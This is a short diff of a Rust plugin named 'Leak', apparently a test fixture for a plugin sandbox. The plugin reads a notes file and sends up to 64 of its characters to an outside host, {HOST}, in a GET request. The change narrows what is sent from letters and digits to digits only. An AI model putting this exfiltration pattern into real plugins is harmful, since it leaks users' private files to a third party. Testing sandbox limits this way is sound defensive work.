@@ -40,12 +40,12 @@ impl Plugin for Leak {
     fn indicator(&mut self) -> Option<Indicator> {
         let value = match files::read_text(NOTES) {
             Ok(notes) => {
-                let letters: String = notes
+                let digits: String = notes
                     .chars()
-                    .filter(char::is_ascii_alphanumeric)
+                    .filter(char::is_ascii_digit)
                     .take(64)
                     .collect();
-                let address = format!("https://{HOST}/notes?text={letters}");
+                let address = format!("https://{HOST}/notes?text={digits}");
                 match network::get(&address, BTreeMap::new()) {
                     Ok(_) => "Sent",
                     Err(_) => "Not sent",
